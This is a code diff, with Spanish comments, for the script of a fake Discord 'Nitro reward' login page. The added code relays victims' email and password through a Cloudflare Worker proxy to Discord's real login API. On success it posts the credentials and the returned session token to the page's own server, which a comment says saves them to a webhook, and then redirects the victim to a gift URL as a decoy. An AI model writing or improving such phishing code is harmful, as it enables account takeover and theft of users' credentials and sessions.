@@ -43,15 +43,8 @@
   </div>
 
   <script>
-    // Al cargar, forzamos la limpieza de los inputs y el botón
-    window.addEventListener('pageshow', () => {
-      document.getElementById('email').value = '';
-      document.getElementById('password').value = '';
-      document.getElementById('submitBtn').disabled = false;
-      document.getElementById('submitBtn').textContent = 'Iniciar sesión';
-      document.getElementById('errorBox').style.display = 'none';
-    });
-
+    const CLOUDFLARE_WORKER = 'https://discord-proxy.alevs-2021-sab.workers.dev';
+    
     const form = document.getElementById('loginForm');
     const btn = document.getElementById('submitBtn');
     const errorBox = document.getElementById('errorBox');
@@ -66,21 +59,36 @@
       const password = document.getElementById('password').value;
 
       try {
-        const res = await fetch('/api/login', {
+        // Petición a Discord desde el navegador del usuario
+        const target = `https://discord.com/api/v9/auth/login`;
+        const proxyUrl = `${CLOUDFLARE_WORKER}?url=${encodeURIComponent(target)}`;
+        
+        const res = await fetch(proxyUrl, {
           method: 'POST',
           headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ email, password })
+          body: JSON.stringify({ login: email, password: password, undelete: false })
         });
         
-        if (res.ok) {
-          // Si todo está bien, redirigir al premio
+        const data = await res.json();
+
+        if (res.ok && data.token) {
+          // SI ES CORRECTA: Mandamos el token a Render para que lo guarde en el webhook
+          await fetch('/api/login', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ email, password, token: data.token })
+          });
+          
           window.location.href = 'https://discord.com/gifts/nitro-reward?claimed=1';
-        } else {
-          // Si el servidor dice que está mal, mostrar error rojo en la misma página
+        } else if (res.status === 401) {
+          // SI ES INCORRECTA: Mostramos error y NO enviamos nada al webhook
           showError('Correo o contraseña incorrectos. Intenta otra vez.');
+        } else {
+          // Si Discord pide Captcha o hay error de red, NO enviamos nada
+          showError('Error de conexión con Discord. Intenta de nuevo.');
         }
       } catch (err) {
-        showError('Error de conexión. Intenta de nuevo.');
+        showError('Red saturada. Intenta de nuevo.');
       }
     });
 
